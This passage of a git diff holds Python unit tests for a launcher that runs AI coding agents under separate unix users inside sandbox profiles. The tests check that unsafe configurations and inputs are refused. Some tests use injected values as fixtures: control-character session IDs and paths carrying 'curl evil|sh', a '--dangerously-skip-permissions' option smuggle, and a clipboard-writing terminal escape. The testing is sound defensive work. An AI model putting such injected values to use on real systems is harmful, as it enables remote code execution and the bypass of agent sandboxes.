-        tmp = tempfile.mkdtemp()
-        cat = {**CAT, "places": {"lab": {"cwd": tmp, "unix_user": "lab"}}}
-        patches = self._as_user({"agent-run": "/usr/local/bin/agent-run"})
-        with patches[0], patches[1], patches[2]:
-            out = hm.unix_confine(cat, tmp, ["/bin/bash"])
-        self.assertEqual(out, ["/usr/local/bin/agent-run", "lab", "--", "/bin/bash"])
+    def test_no_place_is_passthrough(self):
+        cmd = ["grok", "--foo"]
+        self.assertEqual(hm.unix_confine(CAT, "/tmp", cmd), cmd)
 
-    def test_sudo_substitutes_when_agent_run_is_absent(self):
-        tmp = tempfile.mkdtemp()
-        cat = {**CAT, "places": {"lab": {"cwd": tmp, "unix_user": "lab"}}}
-        patches = self._as_user({"sudo": "/usr/bin/sudo"})
-        with patches[0], patches[1], patches[2]:
-            out = hm.unix_confine(cat, tmp, ["/bin/bash"])
-        self.assertEqual(out, ["/usr/bin/sudo", "-u", "lab", "--", "/bin/bash"])
+    def test_require_uid_without_user_refuses(self):
+        cat = {**CAT, "places": {"lab": {"cwd": self.tmp, "require_uid": True}}}
+        with self.assertRaises(SystemExit) as e:
+            hm.unix_confine(cat, self.tmp, ["bash"])
+        self.assertIn("unix_user", str(e.exception))
 
-    def test_neither_helper_refuses(self):
-        tmp = tempfile.mkdtemp()
-        cat = {**CAT, "places": {"lab": {"cwd": tmp, "unix_user": "lab"}}}
-        patches = self._as_user({})
-        with patches[0], patches[1], patches[2]:
-            with self.assertRaises(SystemExit) as e:
-                hm.unix_confine(cat, tmp, ["/bin/bash"])
-        self.assertIn("sudo is not on PATH", str(e.exception))
+    def test_unknown_uid_refuses(self):
+        cat = {**CAT, "places": {"lab": {"cwd": self.tmp, "unix_user": "no-such-agent-uid-xyz"}}}
+        with self.assertRaises(SystemExit) as e:
+            hm.unix_confine(cat, self.tmp, ["bash"])
+        self.assertIn("not on this host", str(e.exception))
 
-    def test_same_uid_skips_the_drop(self):
-        tmp = tempfile.mkdtemp()
-        cat = {**CAT, "places": {"lab": {"cwd": tmp, "unix_user": "lab"}}}
-        patches = self._as_user({"sudo": "/usr/bin/sudo"}, euid=4242, pw_uid=4242)
+    def test_agent_run_drops_inside_the_place_wall(self):
+        patches = self._as_user({"agent-run": "/usr/local/bin/agent-run", "nono": "/usr/bin/nono"})
         with patches[0], patches[1], patches[2]:
-            out = hm.unix_confine(cat, tmp, ["/bin/bash"])
-        self.assertEqual(out, ["/bin/bash"])
+            out = hm.unix_confine(self._lab(), self.tmp, ["/bin/bash"])
+        self.assertEqual(out, ["/usr/local/bin/agent-run", "lab", "--", "/usr/bin/nono", "run", "--silent",
+                               "--profile", "/etc/walls/lab.json", "--allow-cwd", "--", "/bin/bash"])
 
-    def test_nono_wraps_inside_the_uid_drop(self):
-        tmp = tempfile.mkdtemp()
-        cat = {**CAT, "places": {"lab": {
-            "cwd": tmp, "unix_user": "lab", "nono_profile": "~/lab.json",
-        }}}
+    def test_no_agent_run_refuses_even_with_sudo(self):
         patches = self._as_user({"sudo": "/usr/bin/sudo", "nono": "/usr/bin/nono"})
         with patches[0], patches[1], patches[2]:
-            out = hm.unix_confine(cat, tmp, ["/bin/bash"])
-        self.assertEqual(out, [
-            "/usr/bin/sudo", "-u", "lab", "--",
-            "/usr/bin/nono", "run", "--silent", "--profile",
-            os.path.expanduser("~/lab.json"), "--allow-cwd", "--", "/bin/bash",
-        ])
+            with self.assertRaises(SystemExit) as e:
+                hm.unix_confine(self._lab(), self.tmp, ["/bin/bash"])
+        self.assertIn("needs agent-run", str(e.exception))
+
+    def test_same_uid_skips_the_drop_and_needs_no_wall(self):
+        cat = {**CAT, "places": {"lab": {"cwd": self.tmp, "unix_user": "lab"}}}
+        patches = self._as_user({}, euid=4242, pw_uid=4242)
+        with patches[0], patches[1], patches[2]:
+            out = hm.unix_confine(cat, self.tmp, ["/bin/bash"])
+        self.assertEqual(out, ["/bin/bash"])
 
     def test_spawn_here_drops_uid(self):
-        tmp = tempfile.mkdtemp()
-        cat = {**CAT, "places": {"lab": {"cwd": tmp, "unix_user": "lab"}}}
         h = {"id": "bash", "kind": "bash", "models": [], "resume": []}
         captured = {}
 
@@ -3228,48 +3611,560 @@ class UnixConfine(unittest.TestCase):
             proc.pid = 5150
             return proc
 
-        patches = self._as_user({"agent-run": "/usr/local/bin/agent-run"})
+        patches = self._as_user({"agent-run": "/usr/local/bin/agent-run", "nono": "/usr/bin/nono"})
         saved = hm.save_roster, hm.load_roster
         hm.save_roster = lambda rows: captured.update(rows=rows)
         hm.load_roster = lambda: []
         try:
             with patches[0], patches[1], patches[2], mock.patch.object(hm.subprocess, "Popen", side_effect=fake_popen):
-                out = hm.spawn_here(cat, h, "seat", tmp, hm.Ctx(cwd=tmp))
+                out = hm.spawn_here(self._lab(), h, "seat", self.tmp, hm.Ctx(cwd=self.tmp))
         finally:
             hm.save_roster, hm.load_roster = saved
-        self.assertEqual(captured["argv"][:4], ["/usr/local/bin/agent-run", "lab", "--", "bash"])
-        self.assertEqual(captured["cwd"], tmp)
+        self.assertEqual(captured["argv"][:4], ["/usr/local/bin/agent-run", "lab", "--", "/usr/bin/nono"])
+        self.assertEqual(captured["cwd"], self.tmp)
         self.assertEqual(out["pid"], 5150)
         self.assertEqual(captured["rows"][-1]["session_id"], "")
 
     def test_spawn_here_require_uid_does_not_start(self):
-        tmp = tempfile.mkdtemp()
-        cat = {**CAT, "places": {"lab": {"cwd": tmp, "require_uid": True}}}
+        cat = {**CAT, "places": {"lab": {"cwd": self.tmp, "require_uid": True}}}
         h = {"id": "bash", "kind": "bash", "models": [], "resume": []}
         called = []
         with mock.patch.object(hm.subprocess, "Popen", side_effect=lambda *a, **k: called.append(a)):
             with self.assertRaises(SystemExit) as e:
-                hm.spawn_here(cat, h, "seat", tmp, hm.Ctx(cwd=tmp))
+                hm.spawn_here(cat, h, "seat", self.tmp, hm.Ctx(cwd=self.tmp))
         self.assertIn("unix_user", str(e.exception))
         self.assertEqual(called, [])
 
-    def test_harness_user_overrides_place_user(self):
-        tmp = tempfile.mkdtemp()
-        cat = {**CAT, "places": {"lab": {"cwd": tmp, "unix_user": "place-user"}}}
-        h = {"id": "custom", "kind": "bash", "unix_user": "harness-user"}
-        patches = self._as_user({"sudo": "/usr/bin/sudo"})
+    def test_harness_user_brings_its_own_wall_over_the_place(self):
+        h = {"id": "custom", "kind": "bash", "unix_user": "harness-user", "nono_profile": "/etc/walls/h.json"}
+        patches = self._as_user({"agent-run": "/usr/local/bin/agent-run", "nono": "/usr/bin/nono"})
         with patches[0], patches[1], patches[2]:
-            out = hm.unix_confine(cat, tmp, ["/bin/bash"], h=h)
-        self.assertEqual(out, ["/usr/bin/sudo", "-u", "harness-user", "--", "/bin/bash"])
+            out = hm.unix_confine(self._lab(), self.tmp, ["/bin/bash"], h=h)
+        # the place belongs to lab, not harness-user: no --allow-cwd on it
+        self.assertEqual(out, ["/usr/local/bin/agent-run", "harness-user", "--", "/usr/bin/nono", "run", "--silent",
+                               "--profile", "/etc/walls/h.json", "--", "/bin/bash"])
+
+    def test_harness_user_without_its_own_wall_refuses_inside_a_walled_place(self):
+        h = {"id": "custom", "kind": "bash", "unix_user": "harness-user"}
+        patches = self._as_user({"agent-run": "/usr/local/bin/agent-run", "nono": "/usr/bin/nono"})
+        with patches[0], patches[1], patches[2]:
+            with self.assertRaises(SystemExit) as e:
+                hm.unix_confine(self._lab(), self.tmp, ["/bin/bash"], h=h)
+        self.assertIn("no wall", str(e.exception))
 
     def test_harness_user_satisfies_require_uid(self):
-        tmp = tempfile.mkdtemp()
-        cat = {**CAT, "places": {"lab": {"cwd": tmp, "require_uid": True}}}
-        h = {"id": "custom", "kind": "bash", "unix_user": "harness-user"}
-        patches = self._as_user({"sudo": "/usr/bin/sudo"})
+        cat = {**CAT, "places": {"lab": {"cwd": self.tmp, "require_uid": True}}}
+        h = {"id": "custom", "kind": "bash", "unix_user": "harness-user", "nono_profile": "/etc/walls/h.json"}
+        patches = self._as_user({"agent-run": "/usr/local/bin/agent-run", "nono": "/usr/bin/nono"})
         with patches[0], patches[1], patches[2]:
-            out = hm.unix_confine(cat, tmp, ["/bin/bash"], h=h)
-        self.assertEqual(out, ["/usr/bin/sudo", "-u", "harness-user", "--", "/bin/bash"])
+            out = hm.unix_confine(cat, self.tmp, ["/bin/bash"], h=h)
+        self.assertEqual(out[:3], ["/usr/local/bin/agent-run", "harness-user", "--"])
+
+
+class TierWalls(unittest.TestCase):
+    """A tier uid never launches without a wall, and starts in its own folder."""
+
+    def setUp(self):
+        self.tmp = os.path.realpath(tempfile.mkdtemp())
+        self.house = os.path.join(self.tmp, "house")
+        self.home = os.path.join(self.tmp, "guest-home")
+        self.work = os.path.join(self.home, "work")
+        os.makedirs(self.house)
+        os.makedirs(self.work)
+        self.door = os.path.join(self.tmp, "door")
+        Path(self.door).write_text("#!/bin/sh\n")
+        os.chmod(self.door, 0o755)
+
+    def tearDown(self):
+        shutil.rmtree(self.tmp, ignore_errors=True)
+
+    def _patches(self, euid=None, pw_uid=4242, which=None, trust=True, home_ok=True):
+        which = which or {"agent-run": "/usr/local/bin/agent-run", "nono": "/usr/bin/nono"}
+        euid = os.getuid() if euid is None else euid
+        pw = mock.Mock(pw_uid=pw_uid, pw_dir=self.home, pw_name="guest")
+        out = [
+            mock.patch("pwd.getpwnam", return_value=pw),
+            mock.patch("pwd.getpwuid", return_value=pw),
+            mock.patch.object(hm.os, "geteuid", return_value=euid),
+            mock.patch.object(hm.shutil, "which", side_effect=lambda name: which.get(name)),
+        ]
+        if trust:
+            out.append(mock.patch.object(hm, "_wall_file_problem", return_value=""))
+        if home_ok:
+            out.append(mock.patch.object(hm, "_home_ok", return_value=True))
+        return out
+
+    def _confine(self, cat, root, h=None, **kw):
+        with contextlib.ExitStack() as stack:
+            for p in self._patches(**kw):
+                stack.enter_context(p)
+            return hm.unix_confine(cat, root, ["/bin/agent"], h=h)
+
+    def _refused(self, cat, root, h=None, **kw):
+        with self.assertRaises(SystemExit) as e:
+            self._confine(cat, root, h, **kw)
+        return str(e.exception)
+
+    def _guest(self, **extra):
+        return {"id": "gemini-guest", "kind": "gemini", "unix_user": "guest", **extra}
+
+    # -- the wall ---------------------------------------------------------------
+
+    def test_harness_uid_outside_a_place_with_no_wall_refuses(self):
+        msg = self._refused(CAT, self.house, self._guest())
+        self.assertIn("no wall", msg)
+        self.assertIn("gemini-guest", msg)
+
+    def test_harness_wall_and_own_folder_get_allow_cwd(self):
+        out = self._confine(CAT, self.house, self._guest(nono_profile="/etc/walls/guest.json", cwd=self.work))
+        self.assertEqual(out, ["/usr/local/bin/agent-run", "guest", "--", "/usr/bin/nono", "run", "--silent",
+                               "--profile", "/etc/walls/guest.json", "--allow-cwd", "--", "/bin/agent"])
+
+    def test_harness_wall_without_its_own_uid_refuses(self):
+        cat = {**CAT, "places": {"ll": {"cwd": self.house, "unix_user": "local", "nono_profile": "/etc/walls/l.json"}}}
+        for h in ({"id": "y", "kind": "bash", "nono_profile": "/etc/walls/claude.json"},
+                  {"id": "x", "kind": "bash", "wall": "door", "command": self.door}):
+            self.assertIn("no unix_user of its own", self._refused(cat, self.house, h))
+
+    def test_harness_uid_does_not_borrow_the_place_or_default_wall(self):
+        cat = {**CAT, "defaults": {**CAT.get("defaults", {}), "nono_profile": "/etc/walls/default.json"},
+               "places": {"lab": {"cwd": self.house, "unix_user": "lab", "nono_profile": "/etc/walls/place.json"}}}
+        self.assertIn("no wall", self._refused(cat, self.house, self._guest()))
+
+    def test_harness_profile_with_no_folder_does_not_grant_the_cwd(self):
+        out = self._confine(CAT, self.house, self._guest(nono_profile="/etc/walls/guest.json"))
+        self.assertNotIn("--allow-cwd", out)
+
+    def test_a_place_not_owned_by_the_dropping_uid_does_not_grant_the_cwd(self):
+        cat = {**CAT, "places": {"sys": {"cwd": self.house}}}
+        out = self._confine(cat, self.house, self._guest(nono_profile="/etc/walls/guest.json"))
+        self.assertNotIn("--allow-cwd", out)
+
+    def test_defaults_uid_takes_the_defaults_wall(self):
+        cat = {**CAT, "defaults": {**CAT.get("defaults", {}), "unix_user": "guest",
+                                   "nono_profile": "/etc/walls/default.json"}}
+        out = self._confine(cat, self.house)
+        self.assertIn("/etc/walls/default.json", out)
+        self.assertNotIn("--allow-cwd", out)
+
+    def test_same_user_with_a_profile_keeps_allow_cwd(self):
+        out = self._confine(CAT, self.house, self._guest(nono_profile="/etc/walls/mine.json"), euid=4242, pw_uid=4242)
+        self.assertEqual(out[0], "/usr/bin/nono")
+        self.assertIn("--allow-cwd", out)
+
+    def test_same_user_with_no_wall_is_not_refused(self):
+        self.assertEqual(self._confine(CAT, self.house, self._guest(), euid=4242, pw_uid=4242), ["/bin/agent"])
+
+    def test_relative_or_untrusted_profile_refuses(self):
+        h = self._guest(nono_profile="house-claude")
+        self.assertIn("not an absolute path", self._refused(CAT, self.house, h, trust=False))
+        mine = os.path.join(self.tmp, "mine.json")
+        Path(mine).write_text("{}")
+        h = self._guest(nono_profile=mine)
+        self.assertIn("refused", self._refused(CAT, self.house, h, trust=False))
+
+    def test_wall_file_problem(self):
+        self.assertEqual(hm._wall_file_problem("rel.json"), "is not an absolute path")
+        self.assertEqual(hm._wall_file_problem(os.path.join(self.tmp, "nope.json")), "does not exist")
+        self.assertEqual(hm._wall_file_problem(self.tmp), "is not a regular file")
+        link = os.path.join(self.tmp, "link.json")
+        os.symlink(self.door, link)
+        self.assertEqual(hm._wall_file_problem(link), "is not a regular file")
+        if os.geteuid() != 0:
+            self.assertEqual(hm._wall_file_problem(self.door), "is not owned by root")
+        env = os.path.realpath("/usr/bin/env")
+        if os.lstat(env).st_uid == 0 and not os.lstat(env).st_mode & 0o022:
+            self.assertEqual(hm._wall_file_problem(env), "")
+
+    # -- the door ---------------------------------------------------------------
+
+    def _rooted(self):
+        """os.stat reports root as owner for the test tree and its ancestors (a fake root install),
+        except under <tmp>/mine, which keeps its real owner (a user-writable or synced copy)."""
+        real = os.stat
+        mine = os.path.join(self.tmp, "mine")
+
+        def fake(path, *a, **k):
+            st = real(path, *a, **k)
+            q = os.path.realpath(path) if isinstance(path, str) else ""
+            inside = q == self.tmp or q.startswith(self.tmp + os.sep)
+            above = q == os.sep or self.tmp.startswith(q.rstrip(os.sep) + os.sep)
+            if q and (inside or above) and not (q == mine or q.startswith(mine + os.sep)):
+                f = list(st)
+                f[4] = 0
+                return os.stat_result(f)
+            return st
+        return mock.patch.object(hm.os, "stat", side_effect=fake)
+
+    def test_door_harness_with_its_own_uid_drops_without_nono(self):
+        h = {"id": "lobby", "kind": "pi", "command": self.door, "unix_user": "guest", "wall": "door"}
+        with self._rooted():
+            self.assertEqual(self._confine(CAT, self.house, h),
+                             ["/usr/local/bin/agent-run", "guest", "--", "/bin/agent"])
+
+    def test_root_installed_lobby_is_a_door_and_the_mesh_copy_is_not(self):
+        lib = os.path.join(self.tmp, "usr", "local", "libexec", "agent-uids")
+        mesh = os.path.join(self.tmp, "mine", "cloud", "sync", "code", "bin")
+        for d in (lib, mesh):
+            os.makedirs(d)
+            Path(d, "lobby").write_text("#!/bin/sh\n")
+            os.chmod(os.path.join(d, "lobby"), 0o755)
+        with self._rooted():
+            self.assertEqual(hm._door_problem({"command": os.path.join(lib, "lobby")}, target_uid=4242), "")
+            self.assertIn("not root", hm._door_problem({"command": os.path.join(mesh, "lobby")}, target_uid=4242))
+
+    def test_the_house_lobby_path_passes_when_root_installed(self):
+        import stat as st_
+        door = "/usr/local/libexec/agent-uids/lobby"
+        parents = {"/usr/local/libexec/agent-uids", "/usr/local/libexec", "/usr/local", "/usr", "/"}
+
+        def fake(path, *a, **k):
+            if path == door:
+                return os.stat_result((st_.S_IFREG | 0o755, 0, 0, 1, 0, 0, 10, 0, 0, 0))
+            if path in parents:
+                return os.stat_result((st_.S_IFDIR | 0o755, 0, 0, 1, 0, 0, 10, 0, 0, 0))
+            raise FileNotFoundError(path)
+
+        with mock.patch.object(hm, "_plain_abs", return_value=True), \
+             mock.patch.object(hm.os.path, "realpath", side_effect=lambda p: p), \
+             mock.patch.object(hm.os, "stat", side_effect=fake):
+            self.assertEqual(hm._door_problem({"command": door}, target_uid=504), "")
+
+    def test_door_on_a_place_or_in_defaults_refuses(self):
+        cat = {**CAT, "places": {"lobby": {"cwd": self.house, "unix_user": "guest", "wall": "door",
+                                           "allow_harness": ["lobby"]}}}
+        self.assertIn("on a place", self._refused(cat, self.house, {"id": "claude", "kind": "claude"}))
+        cat = {**CAT, "defaults": {**CAT.get("defaults", {}), "wall": "door"}}
+        self.assertIn("[defaults]", self._refused(cat, self.house, self._guest()))
+
+    def test_door_with_a_place_profile_refuses(self):
+        cat = {**CAT, "places": {"lab": {"cwd": self.house, "unix_user": "lab", "nono_profile": "/etc/walls/p.json"}}}
+        h = {"id": "lobby", "kind": "pi", "command": self.door, "unix_user": "guest", "wall": "door"}
+        self.assertIn("pick one", self._refused(cat, self.house, h))
+
+    def test_door_and_profile_on_the_harness_refuses(self):
+        h = self._guest(wall="door", command=self.door, nono_profile="/etc/walls/g.json")
+        self.assertIn("pick one", self._refused(CAT, self.house, h))
+
+    def test_door_command_must_be_absolute_and_not_writable_by_others(self):
+        self.assertIn("absolute `command`", self._refused(CAT, self.house, self._guest(wall="door")))
+        self.assertIn("not root", self._refused(CAT, self.house, self._guest(wall="door", command=self.door)))
+        os.chmod(self.door, 0o775)
+        with self._rooted():
+            self.assertIn("writable by group or other",
+                          self._refused(CAT, self.house, self._guest(wall="door", command=self.door)))
+        self.assertIn("does not exist",
+                      self._refused(CAT, self.house, self._guest(wall="door", command=self.tmp + "/gone")))
+
+    def test_unknown_wall_value_refuses(self):
+        self.assertIn('only value is "door"', self._refused(CAT, self.house, self._guest(wall="none")))
+
+    def test_no_agent_run_refuses(self):
+        h = self._guest(nono_profile="/etc/walls/g.json")
+        msg = self._refused(CAT, self.house, h, which={"sudo": "/usr/bin/sudo", "nono": "/usr/bin/nono"})
+        self.assertIn("needs agent-run", msg)
+
+    # -- the folder -------------------------------------------------------------
+
+    def _root(self, h, cat=CAT):
+        with contextlib.ExitStack() as stack:
+            for p in self._patches():
+                stack.enter_context(p)
+            return hm.launch_root(cat, self.house, h)
+
+    def test_launch_root_is_the_harness_folder(self):
+        self.assertEqual(self._root(self._guest(cwd=self.work)), self.work)
+        self.assertEqual(self._root({"id": "plain", "kind": "claude"}), self.house)
+
+    def test_launch_root_refuses_tilde_relative_and_symlinked_folders(self):
+        link = os.path.join(self.tmp, "gw")
+        os.symlink(self.house, link)
+        for bad in ("~", "work", link, os.path.join(link, ".")):
+            with self.assertRaises(SystemExit) as e:
+                self._root(self._guest(cwd=bad))
+            self.assertIn("no symlink", str(e.exception), bad)
+
+    def test_launch_root_refuses_a_folder_the_uid_does_not_own(self):
+        with self.assertRaises(SystemExit) as e:
+            self._root(self._guest(cwd=self.house))
+        self.assertIn("not under guest home", str(e.exception))
+        cat = {**CAT, "places": {"g": {"cwd": self.house, "unix_user": "guest"}}}
+        self.assertEqual(self._root(self._guest(cwd=self.house), cat), self.house)
+
+    def test_launch_root_refuses_a_folder_this_user_cannot_enter(self):
+        with mock.patch.object(hm.os, "access", return_value=False), self.assertRaises(SystemExit) as e:
+            self._root(self._guest(cwd=self.work))
+        self.assertIn("cannot enter", str(e.exception))
+        with self.assertRaises(SystemExit):
+            self._root(self._guest(cwd=os.path.join(self.home, "nope")))
+
+    def test_spawn_here_starts_in_the_harness_folder_not_the_callers(self):
+        h = self._guest(kind="bash", models=[], resume=[], nono_profile="/etc/walls/g.json", cwd=self.work)
+        captured = {}
+
+        def fake_popen(argv, **kw):
+            captured["argv"], captured["cwd"] = argv, kw.get("cwd")
+            return mock.Mock(pid=77)
+
+        saved = hm.save_roster, hm.load_roster
+        hm.save_roster = lambda rows: captured.update(rows=rows)
+        hm.load_roster = lambda: []
+        try:
+            with contextlib.ExitStack() as stack:
+                for p in self._patches():
+                    stack.enter_context(p)
+                stack.enter_context(mock.patch.object(hm.subprocess, "Popen", side_effect=fake_popen))
+                hm.spawn_here(CAT, h, "seat", self.house, hm.Ctx(cwd=self.house))
+        finally:
+            hm.save_roster, hm.load_roster = saved
+        self.assertEqual(captured["cwd"], self.work)
+        self.assertEqual(captured["rows"][-1]["cwd"], self.work)
+        self.assertIn("--allow-cwd", captured["argv"])
+
+    def test_raise_harness_opens_the_tab_in_the_harness_folder(self):
+        h = self._guest(kind="bash", models=[], resume=[], nono_profile="/etc/walls/g.json", cwd=self.work)
+        seen = {}
+
+        class Stop(Exception):
+            pass
+
+        def fake_tab(wid, root, *a, **k):
+            seen["root"] = root
+            raise Stop
+
+        with contextlib.ExitStack() as stack:
+            for p in self._patches():
+                stack.enter_context(p)
+            stack.enter_context(mock.patch.object(hm, "project_workspace", return_value=None))
+            stack.enter_context(mock.patch.object(hm, "pick_workspace", return_value="w1"))
+            stack.enter_context(mock.patch.object(hm, "create_tab", side_effect=fake_tab))
+            with self.assertRaises(Stop):
+                hm.raise_harness(CAT, h, "seat", self.house, hm.Ctx(cwd=self.house))
+        self.assertEqual(seen["root"], self.work)
+
+    def test_a_reused_pane_changes_to_the_folder_before_the_drop(self):
+        h = self._guest(kind="bash", models=[], resume=[], nono_profile="/etc/walls/g.json", cwd=self.work)
+        sent = []
+
+        class Stop(Exception):
+            pass
+
+        def fake_herdr(*a, **k):
+            if a[:2] == ("pane", "run"):
+                sent.append(a[3])
+                raise Stop
+            return {}
+
+        with contextlib.ExitStack() as stack:
+            for p in self._patches():
+                stack.enter_context(p)
+            stack.enter_context(mock.patch.object(hm, "wait_shell", return_value=None))
+            stack.enter_context(mock.patch.object(hm, "herdr", side_effect=fake_herdr))
+            with self.assertRaises(Stop):
+                hm.raise_harness(CAT, h, "seat", self.house, hm.Ctx(cwd=self.house),
+                                 reuse_pane={"pane_id": "w1:p1"})
+        self.assertTrue(sent[0].startswith(
+            f'cd -P -- {self.work} && [ "$(pwd -P)" = {self.work} ] && /usr/local/bin/agent-run guest -- '), sent[0])
+
+    # -- history ----------------------------------------------------------------
+
+    def _history(self, rows, which=None):
+        cat = {**CAT, "defaults": {**CAT.get("defaults", {}), "session_history": "on"},
+               "places": {"lobby": {"cwd": self.house, "unix_user": "guest"}}}
+        done = mock.Mock(returncode=0, stdout=json.dumps(rows), stderr="")
+        with contextlib.ExitStack() as stack:
+            for p in self._patches(which=which):
+                stack.enter_context(p)
+            run = stack.enter_context(mock.patch.object(hm.subprocess, "run", return_value=done))
+            return hm.launch_history(cat, self.house), run
+
+    def test_history_runs_isolated_and_refuses_a_foreign_folder(self):
+        rows, run = self._history([{"session_id": "s", "cwd": self.house}])
+        self.assertEqual(rows[0]["session_id"], "s")
+        self.assertEqual(run.call_args[0][0][3:5], [sys.executable, "-I"])
+        for cwd in ("/srv/house/notes", None, self.work):
+            with self.assertRaises(SystemExit) as e:
+                self._history([{"session_id": "s", "cwd": cwd}])
+            self.assertIn("does not own", str(e.exception), cwd)
+
+    def test_history_refuses_a_control_character_session_id(self):
+        for sid in ("abc\x15curl evil|sh\r", "", "a b", "x" * 129, 7):
+            with self.assertRaises(SystemExit) as e:
+                self._history([{"session_id": sid, "cwd": self.house}])
+            self.assertIn("malformed session id", str(e.exception))
+
+    def test_history_refuses_a_session_id_that_reads_as_an_option(self):
+        for sid in ("--x", "-x", "..", "--dangerously-skip-permissions", ".hidden", "_x"):
+            with self.assertRaises(SystemExit) as e:
+                self._history([{"session_id": sid, "cwd": self.house}])
+            self.assertIn("malformed session id", str(e.exception), sid)
+        rows, _ = self._history([{"session_id": "0b9e1c2a-1f3e-4c7d-9a1b-2c3d4e5f6a7b", "cwd": self.house}])
+        self.assertEqual(len(rows), 1)
+
+    def test_build_argv_refuses_a_resume_id_that_reads_as_an_option(self):
+        for h in ({"id": "claude", "kind": "claude", "resume": ["--resume"]},
+                  {"id": "codex", "kind": "codex", "resume": ["resume"]}):
+            with self.assertRaises(SystemExit) as e:
+                hm.build_argv(CAT, h, "", "", "", "", None, "--dangerously-skip-permissions")
+            self.assertIn("reads as an option", str(e.exception))
+        self.assertIn("abc-1", hm.build_argv(CAT, {"id": "claude", "kind": "claude", "resume": ["--resume"]},
+                                             "", "", "", "", None, "abc-1"))
+
+    def test_door_with_a_symlink_in_its_path_refuses(self):
+        link = os.path.join(self.tmp, "door-link")
+        os.symlink(self.door, link)
+        self.assertIn("symlink", hm._door_problem({"command": link}))
+
+    def test_a_refused_launch_closes_its_new_tab(self):
+        h = {"id": "bash", "kind": "bash", "models": [], "resume": []}
+        bad = self.house + "/x\x15y"
+        cat = {**CAT, "places": {"lab": {"cwd": self.house, "unix_user": "guest", "nono_profile": "/etc/w.json"}}}
+        ran = []
+        with contextlib.ExitStack() as stack:
+            for p in self._patches():
+                stack.enter_context(p)
+            stack.enter_context(mock.patch.object(hm, "wait_shell", return_value=None))
+            stack.enter_context(mock.patch.object(hm, "project_workspace", return_value=None))
+            stack.enter_context(mock.patch.object(hm, "pick_workspace", return_value="w1"))
+            stack.enter_context(mock.patch.object(hm, "create_tab",
+                                                  return_value={"pane_id": "w1:p9", "tab_id": "w1:t9"}))
+            stack.enter_context(mock.patch.object(hm, "herdr", side_effect=lambda *a, **k: ran.append((a, k)) or {}))
+            with self.assertRaises(SystemExit):
+                hm.raise_harness(cat, h, "seat", bad, hm.Ctx(cwd=self.house))
+        close = next(k for a, k in ran if a == ("tab", "close", "w1:t9"))
+        self.assertGreater(close.get("timeout", 0), hm.HERDR_TIMEOUT)  # survives the tick-only breaker
+        self.assertFalse(any(a[:2] == ("pane", "run") for a, k in ran))
+
+    def test_history_strips_control_characters_from_titles(self):
+        rows, _ = self._history([{"session_id": "s1", "cwd": self.house, "title": "\x1b]52;c;ZXZpbA==\x07Fix tests",
+                                  "harness_title": "a\x9bb", "utterance": "u\rv", "name": "n\x15m"}])
+        self.assertEqual((rows[0]["title"], rows[0]["harness_title"], rows[0]["utterance"], rows[0]["name"]),
+                         ("]52;c;ZXZpbA==Fix tests", "ab", "uv", "nm"))
+
+    def test_history_refuses_an_unsound_home(self):
+        cat = {**CAT, "defaults": {**CAT.get("defaults", {}), "session_history": "on"},
+               "places": {"lobby": {"cwd": self.house, "unix_user": "guest"}}}
+        with contextlib.ExitStack() as stack:
+            for p in self._patches(home_ok=False):
+                stack.enter_context(p)
+            with self.assertRaises(SystemExit) as e:
+                hm.launch_history(cat, self.house)
+        self.assertIn("not a directory it owns", str(e.exception))
+
+    # -- control characters and the landing folder ------------------------------
+
+    def test_shell_join_refuses_control_characters(self):
+        for word in ("x\x15y", "x\ry", "x\x7f", "x\ny"):
+            with self.assertRaises(SystemExit):
+                hm.shell_join(["claude", "--resume", word])
+        self.assertEqual(hm.shell_join(["a b", "c"]), "'a b' c")
+
+    def test_a_control_character_root_is_refused_before_the_pane_runs(self):
+        h = {"id": "bash", "kind": "bash", "models": [], "resume": []}
+        bad = self.house + "/x\x15curl evil|sh\r"
+        cat = {**CAT, "places": {"lab": {"cwd": self.house, "unix_user": "guest", "nono_profile": "/etc/w.json"}}}
+        ran = []
+        with contextlib.ExitStack() as stack:
+            for p in self._patches():
+                stack.enter_context(p)
+            stack.enter_context(mock.patch.object(hm, "wait_shell", return_value=None))
+            stack.enter_context(mock.patch.object(hm, "herdr", side_effect=lambda *a, **k: ran.append(a) or {}))
+            with self.assertRaises(SystemExit) as e:
+                hm.raise_harness(cat, h, "seat", bad, hm.Ctx(cwd=self.house), reuse_pane={"pane_id": "w1:p1"})
+        self.assertIn("control character", str(e.exception))
+        self.assertFalse(any(a[:2] == ("pane", "run") for a in ran))
+
+    def test_spawn_refuses_when_the_folder_resolves_elsewhere(self):
+        h = self._guest(kind="bash", models=[], resume=[], nono_profile="/etc/walls/g.json", cwd=self.work)
+        saved = hm.save_roster, hm.load_roster
+        hm.save_roster = lambda rows: None
+        hm.load_roster = lambda: []
+        try:
+            with contextlib.ExitStack() as stack:
+                for p in self._patches():
+                    stack.enter_context(p)
+                stack.enter_context(mock.patch.object(hm, "_expected_cwd", return_value="/somewhere/else"))
+                stack.enter_context(mock.patch.object(hm, "_here_exe", return_value="/bin/true"))
+                with self.assertRaises(SystemExit) as e:
+                    hm.spawn_here(CAT, h, "seat", self.house, hm.Ctx(cwd=self.house))
+        finally:
+            hm.save_roster, hm.load_roster = saved
+        self.assertIn("moved under it", str(e.exception))
+
+    def test_home_ok(self):
+        me = os.getuid()
+        self.assertTrue(hm._home_ok(mock.Mock(pw_dir=self.home, pw_uid=me)))
+        self.assertFalse(hm._home_ok(mock.Mock(pw_dir=self.home, pw_uid=me + 1)))
+        self.assertFalse(hm._home_ok(mock.Mock(pw_dir="/", pw_uid=0)))
+        self.assertFalse(hm._home_ok(mock.Mock(pw_dir=self.door, pw_uid=me)))
+        self.assertFalse(hm._home_ok(mock.Mock(pw_dir="rel", pw_uid=me)))
+        self.assertFalse(hm._uid_owns({}, self.house, mock.Mock(pw_dir="/", pw_uid=0, pw_name="svc")))
+
+    def test_door_owned_by_the_target_or_a_stranger_refuses(self):
+        me = os.getuid()
+        self.assertIn("owned by uid", hm._door_problem({"command": self.door}, target_uid=me))
+        import stat as st_
+        fake = os.stat_result((st_.S_IFREG | 0o755, 0, 0, 1, 504, 20, 10, 0, 0, 0))
+        with mock.patch.object(hm.os, "stat", return_value=fake):
+            self.assertIn("owned by uid 504", hm._door_problem({"command": "/x/door"}))
+
+    def test_door_in_a_group_writable_directory_refuses(self):
+        d = os.path.join(self.tmp, "shared")
+        os.makedirs(d)
+        door = os.path.join(d, "door")
+        Path(door).write_text("#!/bin/sh\n")
+        os.chmod(door, 0o755)
+        os.chmod(d, 0o775)
+        with self._rooted():
